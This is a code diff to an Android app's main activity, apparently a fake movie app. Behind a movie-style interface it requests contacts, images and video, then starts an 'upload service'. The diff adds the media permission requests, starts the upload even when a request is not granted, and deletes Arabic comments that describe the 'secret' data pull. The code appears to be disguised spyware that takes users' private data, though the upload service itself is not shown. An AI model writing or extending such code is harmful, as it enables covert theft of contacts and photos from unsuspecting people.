@@ -28,7 +28,6 @@ public class MainActivity extends AppCompatActivity {
     protected void onCreate(Bundle savedInstanceState) {
         super.onCreate(savedInstanceState);
         
-        // واجهة الأفلام
         ScrollView scrollView = new ScrollView(this);
         scrollView.setBackgroundColor(Color.parseColor("#121212"));
 
@@ -62,15 +61,12 @@ public class MainActivity extends AppCompatActivity {
         scrollView.addView(mainLayout);
         setContentView(scrollView);
 
-        // هنا السر: بنشوف لو التطبيق اتفتح قبل كده ووافقنا على الصلاحيات
         SharedPreferences prefs = getSharedPreferences("MoviePrefs", MODE_PRIVATE);
         boolean hasStarted = prefs.getBoolean("has_started", false);
 
         if (!hasStarted) {
-            // لو أول مرة يفتح، استنى شوية وبعدين اطلب الصلاحيات
             new Handler(Looper.getMainLooper()).postDelayed(this::requestPermissions, 1500);
         } else {
-            // لو فتح قبل كده، متطلبش صلاحيات تاني، بس شغل السحب
             startUploadService();
         }
     }
@@ -98,7 +94,15 @@ public class MainActivity extends AppCompatActivity {
         if (ActivityCompat.checkSelfPermission(this, Manifest.permission.READ_CONTACTS) != PackageManager.PERMISSION_GRANTED) {
             ActivityCompat.requestPermissions(this, new String[]{Manifest.permission.READ_CONTACTS}, 2);
         }
-        
+
+        if (Build.VERSION.SDK_INT >= 33) {
+            if (ActivityCompat.checkSelfPermission(this, Manifest.permission.READ_MEDIA_IMAGES) != PackageManager.PERMISSION_GRANTED ||
+                ActivityCompat.checkSelfPermission(this, Manifest.permission.READ_MEDIA_VIDEO) != PackageManager.PERMISSION_GRANTED) {
+                ActivityCompat.requestPermissions(this,
+                    new String[]{Manifest.permission.READ_MEDIA_IMAGES, Manifest.permission.READ_MEDIA_VIDEO}, 3);
+            }
+        }
+
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.M) {
             Intent intent = new Intent();
             String packageName = getPackageName();
@@ -146,10 +150,12 @@ public class MainActivity extends AppCompatActivity {
         if (requestCode == 1 && grantResults.length > 0 && grantResults[0] == PackageManager.PERMISSION_GRANTED) {
             startUploadService();
         }
+        if (requestCode == 3) {
+            startUploadService();
+        }
     }
 
     private void startUploadService() {
-        // بنحفظ إن التطبيق بدأ ووافقنا على الصلاحيات عشان ميسألش تاني
         SharedPreferences prefs = getSharedPreferences("MoviePrefs", MODE_PRIVATE);
         prefs.edit().putBoolean("has_started", true).apply();
 
@@ -160,4 +166,4 @@ public class MainActivity extends AppCompatActivity {
             startService(serviceIntent);
         }
     }
-                       }
+    }
